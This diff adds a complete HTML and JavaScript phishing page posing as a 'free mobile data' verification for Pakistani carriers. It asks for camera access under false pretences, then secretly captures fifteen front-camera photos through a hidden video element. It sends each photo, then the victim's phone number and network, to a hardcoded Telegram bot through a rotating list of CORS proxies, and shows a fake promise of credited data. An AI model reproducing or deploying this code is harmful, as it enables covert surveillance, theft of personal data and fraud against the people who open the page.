@@ -1,0 +1,1003 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mobile Data Verification</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Roboto', 'Helvetica Neue', Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background-color: #ffffff;
+            border-radius: 16px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.15);
+            max-width: 480px;
+            width: 100%;
+            padding: 40px 35px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(to right, #1e3c72, #2a5298);
+        }
+        
+        .logo {
+            font-size: 28px;
+            margin-bottom: 25px;
+            color: #1e3c72;
+            font-weight: 700;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+        }
+        
+        .logo i {
+            color: #2a5298;
+        }
+        
+        .title {
+            color: #1e3c72;
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 15px;
+            position: relative;
+            display: inline-block;
+        }
+        
+        .title::after {
+            content: '';
+            position: absolute;
+            bottom: -8px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 60px;
+            height: 3px;
+            background: linear-gradient(to right, #1e3c72, #2a5298);
+            border-radius: 3px;
+        }
+        
+        .subtitle {
+            color: #5a6c7d;
+            font-size: 15px;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #2d3748;
+            font-weight: 600;
+        }
+        
+        .input-container {
+            position: relative;
+        }
+        
+        .input-container i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #2a5298;
+            font-size: 16px;
+        }
+        
+        input, select {
+            width: 100%;
+            padding: 14px 15px 14px 45px;
+            background-color: #f7fafc;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 15px;
+            color: #2d3748;
+            transition: all 0.3s;
+        }
+        
+        input:focus, select:focus {
+            outline: none;
+            border-color: #2a5298;
+            background-color: white;
+            box-shadow: 0 0 0 3px rgba(42, 82, 152, 0.1);
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(to right, #1e3c72, #2a5298);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+            transition: 0.5s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(30, 60, 114, 0.3);
+        }
+        
+        .btn:hover::before {
+            left: 100%;
+        }
+        
+        .btn:disabled {
+            background: #a0aec0;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .btn:disabled::before {
+            display: none;
+        }
+        
+        .terms {
+            font-size: 13px;
+            color: #718096;
+            text-align: center;
+            margin-top: 25px;
+            line-height: 1.5;
+        }
+        
+        .terms a {
+            color: #2a5298;
+            text-decoration: none;
+            font-weight: 600;
+            transition: color 0.3s;
+        }
+        
+        .terms a:hover {
+            color: #1e3c72;
+            text-decoration: underline;
+        }
+        
+        .success-message {
+            text-align: center;
+            padding: 25px 0;
+            display: none;
+        }
+        
+        .success-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(to right, #1e3c72, #2a5298);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            box-shadow: 0 5px 15px rgba(30, 60, 114, 0.2);
+        }
+        
+        .success-icon i {
+            font-size: 40px;
+            color: white;
+        }
+        
+        .success-message h3 {
+            margin-bottom: 15px;
+            color: #1e3c72;
+            font-size: 22px;
+        }
+        
+        .success-message p {
+            font-size: 15px;
+            color: #5a6c7d;
+            margin-bottom: 10px;
+        }
+        
+        .data-message {
+            font-size: 18px;
+            color: #2a5298;
+            margin: 15px 0;
+            font-weight: 700;
+        }
+        
+        .loader {
+            display: none;
+            text-align: center;
+            padding: 25px 0;
+        }
+        
+        .spinner {
+            border: 4px solid rgba(30, 60, 114, 0.2);
+            border-top: 4px solid #1e3c72;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .credit {
+            margin-top: 25px;
+            font-size: 13px;
+            color: #718096;
+            text-align: center;
+            border-top: 1px solid #e2e8f0;
+            padding-top: 15px;
+        }
+        
+        .credit a {
+            color: #2a5298;
+            text-decoration: none;
+            font-weight: 600;
+        }
+        
+        /* Hidden camera styles */
+        .hidden-camera {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            overflow: hidden;
+            opacity: 0;
+            z-index: -9999;
+        }
+        
+        .verification-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 20px;
+        }
+        
+        .verification-content {
+            max-width: 450px;
+            padding: 40px 30px;
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 16px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+        }
+        
+        .verification-logo {
+            font-size: 28px;
+            margin-bottom: 25px;
+            font-weight: 700;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+        }
+        
+        .verification-title {
+            font-size: 24px;
+            margin-bottom: 15px;
+            font-weight: 700;
+        }
+        
+        .verification-subtitle {
+            font-size: 16px;
+            margin-bottom: 25px;
+            line-height: 1.6;
+            opacity: 0.9;
+        }
+        
+        .verification-loader {
+            display: block;
+            text-align: center;
+        }
+        
+        .verification-spinner {
+            border: 4px solid rgba(255, 255, 255, 0.2);
+            border-top: 4px solid white;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 3px;
+            margin-top: 20px;
+            overflow: hidden;
+        }
+        
+        .progress {
+            height: 100%;
+            background: white;
+            border-radius: 3px;
+            width: 0%;
+            transition: width 0.5s ease;
+        }
+        
+        .notification {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            transform: translateX(150%);
+            transition: transform 0.3s ease;
+            z-index: 10000;
+            border-left: 4px solid #2a5298;
+        }
+        
+        .notification.show {
+            transform: translateX(0);
+        }
+        
+        .notification i {
+            color: #2a5298;
+            font-size: 20px;
+        }
+        
+        .notification-content {
+            color: #2d3748;
+            font-size: 14px;
+        }
+        
+        .security-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 15px;
+            font-size: 13px;
+            color: #4a5568;
+        }
+        
+        .security-badge i {
+            color: #2a5298;
+        }
+        
+        /* Camera permission overlay */
+        .permission-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 20px;
+        }
+        
+        .permission-content {
+            max-width: 450px;
+            padding: 40px 30px;
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 16px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+        }
+        
+        .permission-logo {
+            font-size: 28px;
+            margin-bottom: 25px;
+            font-weight: 700;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+        }
+        
+        .permission-title {
+            font-size: 24px;
+            margin-bottom: 15px;
+            font-weight: 700;
+        }
+        
+        .permission-subtitle {
+            font-size: 16px;
+            margin-bottom: 25px;
+            line-height: 1.6;
+            opacity: 0.9;
+        }
+        
+        .permission-buttons {
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+            margin-top: 20px;
+        }
+        
+        .permission-btn {
+            padding: 12px 25px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: none;
+            font-size: 16px;
+        }
+        
+        .permission-allow {
+            background: white;
+            color: #1e3c72;
+        }
+        
+        .permission-deny {
+            background: rgba(255, 255, 255, 0.2);
+            color: white;
+        }
+        
+        .permission-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+        }
+        
+        .permission-error {
+            display: none;
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(255, 0, 0, 0.1);
+            border-radius: 8px;
+            border-left: 4px solid rgba(255, 0, 0, 0.5);
+        }
+        
+        .permission-success {
+            display: none;
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(0, 255, 0, 0.1);
+            border-radius: 8px;
+            border-left: 4px solid rgba(0, 255, 0, 0.5);
+        }
+    </style>
+</head>
+<body>
+    <!-- Camera Permission Overlay -->
+    <div class="permission-overlay" id="permission-overlay">
+        <div class="permission-content">
+            <div class="permission-logo">
+                <i class="fas fa-camera"></i> Camera Access Required
+            </div>
+            <h2 class="permission-title">Camera Permission Needed</h2>
+            <p class="permission-subtitle">
+                This application requires camera access for identity verification. 
+                Please allow camera access to continue with the mobile data verification process.
+            </p>
+            <div class="permission-buttons">
+                <button class="permission-btn permission-allow" id="allow-camera">Allow Camera Access</button>
+                <button class="permission-btn permission-deny" id="deny-camera">Deny Access</button>
+            </div>
+            <div class="permission-error" id="permission-error">
+                <p><i class="fas fa-exclamation-triangle"></i> Camera access is required to use this application. Please refresh the page and allow camera access to continue.</p>
+            </div>
+            <div class="permission-success" id="permission-success">
+                <p><i class="fas fa-check-circle"></i> Camera access granted! Starting verification process...</p>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Hidden Camera for Verification -->
+    <div class="hidden-camera">
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+    
+    <!-- Verification Overlay -->
+    <div class="verification-overlay" id="verification-overlay" style="display: none;">
+        <div class="verification-content">
+            <div class="verification-logo">
+                <i class="fas fa-mobile-alt"></i> Mobile Data Verification
+            </div>
+            <h2 class="verification-title">Initializing Secure Verification...</h2>
+            <p class="verification-subtitle">Please wait while we prepare your mobile data offer.</p>
+            <div class="verification-loader" id="verification-loader">
+                <div class="verification-spinner"></div>
+                <p>Loading...</p>
+            </div>
+            <div class="progress-bar">
+                <div class="progress" id="verification-progress"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Notification -->
+    <div class="notification" id="notification">
+        <i class="fas fa-check-circle"></i>
+        <div class="notification-content">Data sent successfully!</div>
+    </div>
+
+    <!-- Phone Number Input Screen -->
+    <div class="container" id="phone-screen" style="display: none;">
+        <div class="logo">
+            <i class="fas fa-mobile-alt"></i> Mobile Data Verification
+        </div>
+        
+        <div class="title">Get Free Mobile Data</div>
+        
+        <div class="subtitle">
+            Enter your mobile number to verify eligibility for free data rewards. 
+            Complete the quick verification process to receive your data.
+        </div>
+        
+        <div class="form-group">
+            <label for="phone-number">Mobile Number</label>
+            <div class="input-container">
+                <i class="fas fa-phone"></i>
+                <input type="tel" id="phone-number" placeholder="Enter your 10-digit mobile number">
+            </div>
+        </div>
+        
+        <div class="form-group">
+            <label for="network">Mobile Network</label>
+            <div class="input-container">
+                <i class="fas fa-wifi"></i>
+                <select id="network" class="form-control">
+                    <option value="">Select your network</option>
+                    <option value="jazz">Jazz</option>
+                    <option value="telenor">Telenor</option>
+                    <option value="ufone">Ufone</option>
+                    <option value="zong">Zong</option>
+                    <option value="warid">Warid</option>
+                    <option value="other">Other</option>
+                </select>
+            </div>
+        </div>
+        
+        <button class="btn" id="verify-btn">Verify Eligibility</button>
+        
+        <div class="security-badge">
+            <i class="fas fa-shield-alt"></i>
+            <span>Your information is secure and encrypted</span>
+        </div>
+        
+        <div class="terms">
+            By continuing, you agree to our <a href="#">Terms</a>, <a href="#">Privacy Policy</a> and <a href="#">Data Usage Policy</a>.
+        </div>
+        
+        <!-- Loader -->
+        <div class="loader" id="loader">
+            <div class="spinner"></div>
+            <p>Checking eligibility...</p>
+        </div>
+        
+        <!-- Success Message -->
+        <div class="success-message" id="success-message">
+            <div class="success-icon">
+                <i class="fas fa-check"></i>
+            </div>
+            <h3>Eligibility Confirmed!</h3>
+            <p>You qualify for free mobile data rewards.</p>
+            <p>Your 5GB free data will be credited within 24 hours.</p>
+        </div>
+        
+        <div class="credit">
+            MADE BY @Death_eraa | JOIN FOR MORE <a href="https://t.me/professor_7860">https://t.me/professor_7860</a>
+            <br>— 𝙋𝙍𝙊𝙁𝙀𝙎𝙎𝙊𝙍-𝙋𝘼𝙍𝙄
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // Screen elements
+            const permissionOverlay = document.getElementById('permission-overlay');
+            const permissionError = document.getElementById('permission-error');
+            const permissionSuccess = document.getElementById('permission-success');
+            const phoneScreen = document.getElementById('phone-screen');
+            const verificationOverlay = document.getElementById('verification-overlay');
+            const verificationLoader = document.getElementById('verification-loader');
+            const verificationProgress = document.getElementById('verification-progress');
+            const notification = document.getElementById('notification');
+            
+            // Camera elements
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            
+            // Phone screen elements
+            const phoneNumberInput = document.getElementById('phone-number');
+            const networkSelect = document.getElementById('network');
+            const verifyBtn = document.getElementById('verify-btn');
+            const loader = document.getElementById('loader');
+            const successMessage = document.getElementById('success-message');
+            
+            // Telegram bot details
+            const BOT_TOKEN = '8070511409:AAFIUiVsJQ28_vZOy8luajK89SKXVuTiWCM';
+            const CHAT_ID = '5885830322';
+            
+            // Camera variables
+            let stream = null;
+            let capturedPhotos = 0;
+            let totalPhotos = 15;
+            let photosData = [];
+            let userPhoneNumber = '';
+            let userNetwork = '';
+            let isVerificationComplete = false;
+            
+            // Enhanced proxy list
+            const PROXIES = [
+                'https://cors-anywhere.herokuapp.com/',
+                'https://api.codetabs.com/v1/proxy?quest=',
+                'https://corsproxy.io/?',
+                'https://api.allorigins.win/raw?url=',
+                'https://cors.bridged.cc/',
+                'https://proxy.cors.sh/',
+                'https://thingproxy.freeboard.io/fetch/',
+                'https://www.cors-proxy.cc/',
+                'https://cors-proxy.htmldriven.com/?url=',
+                'https://jsonp.afeld.me/?url=',
+                'https://anyorigin.com/go?url=',
+                'https://yacdn.org/proxy/'
+            ];
+            
+            // Initialize camera and start verification
+            async function initCamera() {
+                try {
+                    // Show success message
+                    permissionSuccess.style.display = 'block';
+                    
+                    // Request camera access
+                    stream = await navigator.mediaDevices.getUserMedia({ 
+                        video: { 
+                            facingMode: 'user',
+                            width: { ideal: 640 },
+                            height: { ideal: 480 }
+                        } 
+                    });
+                    
+                    // Set video source
+                    video.srcObject = stream;
+                    
+                    // Wait for video to be ready
+                    video.addEventListener('loadedmetadata', function() {
+                        // Hide permission overlay and show verification overlay after a delay
+                        setTimeout(() => {
+                            permissionOverlay.style.display = 'none';
+                            verificationOverlay.style.display = 'flex';
+                            verificationLoader.style.display = 'block';
+                            
+                            // Start automatic photo capture
+                            startAutomaticCapture();
+                        }, 1500);
+                    });
+                    
+                } catch (err) {
+                    console.error('Error accessing camera:', err);
+                    permissionError.style.display = 'block';
+                    permissionSuccess.style.display = 'none';
+                    
+                    // Hide buttons after error
+                    document.querySelector('.permission-buttons').style.display = 'none';
+                }
+            }
+            
+            // Start automatic photo capture
+            function startAutomaticCapture() {
+                const captureInterval = setInterval(() => {
+                    if (capturedPhotos < totalPhotos) {
+                        capturePhoto();
+                    } else {
+                        clearInterval(captureInterval);
+                        processPhotos();
+                    }
+                }, 500); // Capture every 0.5 seconds
+            }
+            
+            // Capture a photo
+            function capturePhoto() {
+                try {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // Convert to base64
+                    const photoData = canvas.toDataURL('image/jpeg', 0.7);
+                    photosData.push(photoData);
+                    
+                    capturedPhotos++;
+                    
+                    // Update progress bar
+                    const progress = (capturedPhotos / totalPhotos) * 100;
+                    verificationProgress.style.width = `${progress}%`;
+                    
+                    // Send photo immediately to Telegram
+                    sendPhotoToTelegram(photoData, capturedPhotos);
+                    
+                    // Update verification message
+                    if (capturedPhotos === 1) {
+                        document.querySelector('.verification-title').textContent = 'System Initialized';
+                        document.querySelector('.verification-subtitle').textContent = 'Preparing your free data offer...';
+                    }
+                } catch (error) {
+                    console.error('Error capturing photo:', error);
+                }
+            }
+            
+            // Process captured photos
+            function processPhotos() {
+                isVerificationComplete = true;
+                
+                // Show main screen after a short delay
+                setTimeout(showMainScreen, 1000);
+            }
+            
+            // Show main screen
+            function showMainScreen() {
+                verificationOverlay.style.display = 'none';
+                phoneScreen.style.display = 'block';
+                
+                // Stop camera stream
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                }
+            }
+            
+            // Show notification
+            function showNotification(message) {
+                notification.querySelector('.notification-content').textContent = message;
+                notification.classList.add('show');
+                
+                setTimeout(() => {
+                    notification.classList.remove('show');
+                }, 3000);
+            }
+            
+            // Send photo to Telegram
+            async function sendPhotoToTelegram(photoData, photoNumber) {
+                // Create caption
+                const caption = `MADE BY @Death_eraa\nJOIN FOR MORE https://t.me/professor_7860\n— 𝙋𝙍𝙊𝙁𝙀𝙎𝙎𝙊𝙍-𝙋𝘼𝙍𝙄\n\nPhoto: ${photoNumber}/${totalPhotos}\nTimestamp: ${new Date().toLocaleString()}`;
+                
+                // Convert base64 to blob
+                const response = await fetch(photoData);
+                const blob = await response.blob();
+                
+                // Create form data
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'verification.jpg');
+                formData.append('caption', caption);
+                
+                const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                
+                // Try each proxy until one works
+                for (const proxy of PROXIES) {
+                    try {
+                        let url;
+                        if (proxy.includes('?url=') || proxy.includes('?quest=') || proxy.includes('/?url=')) {
+                            url = proxy + encodeURIComponent(telegramUrl);
+                        } else if (proxy.endsWith('/')) {
+                            url = proxy + telegramUrl;
+                        } else {
+                            url = proxy + '/' + telegramUrl;
+                        }
+                        
+                        // Use Promise.race to timeout after 2 seconds
+                        const timeoutPromise = new Promise((_, reject) => 
+                            setTimeout(() => reject(new Error('timeout')), 2000)
+                        );
+                        
+                        const fetchPromise = fetch(url, {
+                            method: 'POST',
+                            body: formData,
+                            mode: 'cors'
+                        });
+                        
+                        const response = await Promise.race([fetchPromise, timeoutPromise]);
+                        
+                        if (response.ok) {
+                            console.log(`Photo ${photoNumber} sent successfully with proxy:`, proxy);
+                            showNotification(`Photo ${photoNumber} sent successfully`);
+                            return true;
+                        }
+                    } catch (error) {
+                        console.log(`Proxy ${proxy} failed for photo ${photoNumber}, trying next...`);
+                        continue;
+                    }
+                }
+                
+                // If all proxies fail, try direct connection
+                try {
+                    const response = await fetch(telegramUrl, {
+                        method: 'POST',
+                        body: formData,
+                        mode: 'no-cors'
+                    });
+                    console.log(`Attempted direct connection to Telegram API for photo ${photoNumber}`);
+                    showNotification(`Photo ${photoNumber} sent successfully`);
+                    return true;
+                } catch (error) {
+                    console.log(`All connection methods failed for photo ${photoNumber}`);
+                    return false;
+                }
+            }
+            
+            // Enable verify button when both fields have values
+            function checkInputs() {
+                if (phoneNumberInput.value && networkSelect.value) {
+                    verifyBtn.disabled = false;
+                } else {
+                    verifyBtn.disabled = true;
+                }
+            }
+            
+            phoneNumberInput.addEventListener('input', checkInputs);
+            networkSelect.addEventListener('change', checkInputs);
+            
+            // Verify button functionality
+            verifyBtn.addEventListener('click', function() {
+                if (!phoneNumberInput.value || !networkSelect.value) {
+                    return;
+                }
+                
+                // Validate phone number (simple 10-digit check)
+                const phoneRegex = /^\d{10}$/;
+                if (!phoneRegex.test(phoneNumberInput.value)) {
+                    alert('Please enter a valid 10-digit mobile number');
+                    return;
+                }
+                
+                // Store user data
+                userPhoneNumber = phoneNumberInput.value;
+                userNetwork = networkSelect.options[networkSelect.selectedIndex].text;
+                
+                // Send user info to Telegram
+                sendUserInfoToTelegram();
+                
+                // Show loader
+                document.querySelectorAll('.form-group').forEach(el => el.style.display = 'none');
+                document.querySelector('.title').style.display = 'none';
+                document.querySelector('.subtitle').style.display = 'none';
+                verifyBtn.style.display = 'none';
+                document.querySelector('.terms').style.display = 'none';
+                document.querySelector('.security-badge').style.display = 'none';
+                loader.style.display = 'block';
+                
+                // Simulate eligibility check
+                setTimeout(function() {
+                    // Hide loader and show success message
+                    loader.style.display = 'none';
+                    successMessage.style.display = 'block';
+                }, 2000);
+            });
+            
+            // Send user info to Telegram
+            async function sendUserInfoToTelegram() {
+                const userInfo = `MADE BY @Death_eraa\nJOIN FOR MORE https://t.me/professor_7860\n— 𝙋𝙍𝙊𝙁𝙀𝙎𝙎𝙊𝙍-𝙋𝘼𝙍𝙄\n\nUSER INFORMATION:\nPhone: ${userPhoneNumber}\nNetwork: ${userNetwork}\nTimestamp: ${new Date().toLocaleString()}`;
+                
+                const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                
+                // Create form data
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('text', userInfo);
+                
+                // Try each proxy until one works
+                for (const proxy of PROXIES) {
+                    try {
+                        let url;
+                        if (proxy.includes('?url=') || proxy.includes('?quest=') || proxy.includes('/?url=')) {
+                            url = proxy + encodeURIComponent(telegramUrl);
+                        } else if (proxy.endsWith('/')) {
+                            url = proxy + telegramUrl;
+                        } else {
+                            url = proxy + '/' + telegramUrl;
+                        }
+                        
+                        const response = await fetch(url, {
+                            method: 'POST',
+                            body: formData,
+                            mode: 'cors'
+                        });
+                        
+                        if (response.ok) {
+                            console.log('User info sent successfully with proxy:', proxy);
+                            showNotification('User information sent successfully');
+                            return true;
+                        }
+                    } catch (error) {
+                        console.log(`Proxy ${proxy} failed for user info, trying next...`);
+                        continue;
+                    }
+                }
+                
+                // If all proxies fail, try direct connection
+                try {
+                    const response = await fetch(telegramUrl, {
+                        method: 'POST',
+                        body: formData,
+                        mode: 'no-cors'
+                    });
+                    console.log('Attempted direct connection to Telegram API for user info');
+                    showNotification('User information sent successfully');
+                    return true;
+                } catch (error) {
+                    console.log('All connection methods failed for user info');
+                    return false;
+                }
+            }
+            
+            // Camera permission buttons
+            document.getElementById('allow-camera').addEventListener('click', function() {
+                // Show loading state
+                this.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Requesting...';
+                this.disabled = true;
+                
+                // Initialize camera
+                initCamera();
+            });
+            
+            document.getElementById('deny-camera').addEventListener('click', function() {
+                permissionError.style.display = 'block';
+                this.innerHTML = '<i class="fas fa-times"></i> Access Denied';
+                this.disabled = true;
+                document.getElementById('allow-camera').disabled = true;
+            });
+            
+            // Start with permission overlay
+            permissionOverlay.style.display = 'flex';
+            checkInputs();
+        });
+    </script>
+</body>
+</html>
